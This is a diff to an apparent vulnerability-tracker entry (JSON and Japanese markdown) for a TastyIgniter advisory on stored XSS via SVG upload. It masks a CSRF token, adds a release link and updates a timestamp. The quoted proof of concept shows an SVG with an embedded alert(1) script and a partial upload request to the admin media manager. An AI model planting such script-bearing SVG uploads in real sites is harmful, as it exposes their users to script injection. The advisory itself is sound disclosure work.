@@ -6,7 +6,7 @@
     "GHSA-mqg7-fw3f-mhp7"
   ],
   "title": "TastyIgniter allows stored XSS via file upload",
-  "summary": "### Summary Stored XSS via uploading SVG files ### Details It is possible to upload SVG files that contains XSS. ### PoC - login as admin - create the following SVG file ``` <svg xmlns=\"http://www.w3.org/2000/svg\" width=\"400\" height=\"400\" viewBox=\"0 0 124 124\" fill=\"none\"> <rect width=\"124\" height=\"124\" rx=\"24\" fill=\"#000000\"/> <script type=\"text/javascript\"> alert(1); </script> </svg> ``` - upload the SVG file in media manager ``` POST /admin/media_manager HTTP/1.1 Host: localhost:8888 Content-Length: 514 sec-ch-ua-platform: \"Linux\" X-CSRF-TOKEN: 2vv3ZKpvfj2SkbbJzqmf8G053mNXqPLktxqd5eMx Cache",
+  "summary": "### Summary Stored XSS via uploading SVG files ### Details It is possible to upload SVG files that contains XSS. ### PoC - login as admin - create the following SVG file ``` <svg xmlns=\"http://www.w3.org/2000/svg\" width=\"400\" height=\"400\" viewBox=\"0 0 124 124\" fill=\"none\"> <rect width=\"124\" height=\"124\" rx=\"24\" fill=\"#000000\"/> <script type=\"text/javascript\"> alert(1); </script> </svg> ``` - upload the SVG file in media manager ``` POST /admin/media_manager HTTP/1.1 Host: localhost:8888 Content-Length: 514 sec-ch-ua-platform: \"Linux\" X-CSRF-TOKEN: ##### Cache-Control: no-cache Accept-Language:",
   "translation": "none",
   "severity": "medium",
   "cvssScore": 6.8,
@@ -57,10 +57,16 @@
       "url": "https://github.com/tastyigniter/core/releases/tag/v4.3.1",
       "host": "github.com",
       "label": "github.com"
+    },
+    {
+      "kind": "reference",
+      "url": "https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1",
+      "host": "github.com",
+      "label": "github.com"
     }
   ],
   "publishedAt": "2026-11-25T21:52:15Z",
-  "updatedAt": "2026-11-25T21:52:16Z",
+  "updatedAt": "2026-12-04T17:16:21Z",
   "firstSeenAt": "2026-11-26T04:41:30.937Z",
   "week": "2026-W48"
 }
@@ -76,7 +82,7 @@
 
 ## 原文
 
-\#\#\# Summary Stored XSS via uploading SVG files \#\#\# Details It is possible to upload SVG files that contains XSS\. \#\#\# PoC \- login as admin \- create the following SVG file \`\`\` &lt;svg xmlns\="http\://www\.w3\.org/2000/svg" width\="400" height\="400" viewBox\="0 0 124 124" fill\="none"&gt; &lt;rect width\="124" height\="124" rx\="24" fill\="\#000000"/&gt; &lt;script type\="text/javascript"&gt; alert\(1\); &lt;/script&gt; &lt;/svg&gt; \`\`\` \- upload the SVG file in media manager \`\`\` POST /admin/media\_manager HTTP/1\.1 Host\: localhost\:8888 Content\-Length\: 514 sec\-ch\-ua\-platform\: "Linux" X\-CSRF\-TOKEN\: 2vv3ZKpvfj2SkbbJzqmf8G053mNXqPLktxqd5eMx Cache
+\#\#\# Summary Stored XSS via uploading SVG files \#\#\# Details It is possible to upload SVG files that contains XSS\. \#\#\# PoC \- login as admin \- create the following SVG file \`\`\` &lt;svg xmlns\="http\://www\.w3\.org/2000/svg" width\="400" height\="400" viewBox\="0 0 124 124" fill\="none"&gt; &lt;rect width\="124" height\="124" rx\="24" fill\="\#000000"/&gt; &lt;script type\="text/javascript"&gt; alert\(1\); &lt;/script&gt; &lt;/svg&gt; \`\`\` \- upload the SVG file in media manager \`\`\` POST /admin/media\_manager HTTP/1\.1 Host\: localhost\:8888 Content\-Length\: 514 sec\-ch\-ua\-platform\: "Linux" X\-CSRF\-TOKEN\: \#\#\#\#\# Cache\-Control\: no\-cache Accept\-Language\:
 
 ## リンク
 
@@ -85,3 +91,4 @@
 - [GitHub Advisory GHSA\-mqg7\-fw3f\-mhp7](<https://github.com/advisories/GHSA-mqg7-fw3f-mhp7>)
 - [修正 \(github\.com\)](<https://github.com/tastyigniter/core/commit/c6f99d7f47d20c144721c7a1044213f52c9b570f>)
 - [github\.com](<https://github.com/tastyigniter/core/releases/tag/v4.3.1>)
+- [github\.com](<https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1>)
